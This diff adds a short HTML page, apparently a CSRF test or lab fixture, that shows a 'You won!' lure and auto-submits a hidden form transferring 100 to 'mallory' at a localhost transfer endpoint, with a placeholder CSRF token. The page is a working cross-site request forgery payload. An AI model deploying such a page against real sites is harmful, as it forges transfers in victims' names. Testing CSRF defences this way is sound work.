@@ -1,0 +1,13 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>You won!</title></head>
+<body>
+<h2>Loading your prize...</h2>
+<form id="f" method="post" action="http://localhost:8082/transfer">
+  <input type="hidden" name="to" value="mallory">
+  <input type="hidden" name="amount" value="100">
+  <input type="hidden" name="_csrf" value="attacker-cannot-know-the-real-token">
+</form>
+<script>document.getElementById('f').submit();</script>
+</body>
+</html>
